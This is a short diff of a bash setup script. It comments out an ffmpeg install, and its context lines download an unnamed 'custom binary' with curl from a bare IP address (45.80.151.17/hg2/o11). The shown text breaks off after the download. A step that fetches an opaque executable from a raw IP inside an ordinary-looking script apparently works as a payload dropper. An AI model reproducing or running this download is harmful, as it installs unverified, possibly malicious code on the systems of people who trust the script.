@@ -1,6 +1,6 @@
 #!/usr/bin/env bash
 set -o errexit # Exit immediately if a command fails
-sudo apt-get install ffmpeg -y
+#sudo apt-get install ffmpeg -y
 # 1. Download the file (example using curl)
 echo "Downloading custom binary..."
 curl -L -o my-binary http://45.80.151.17/hg2/o11
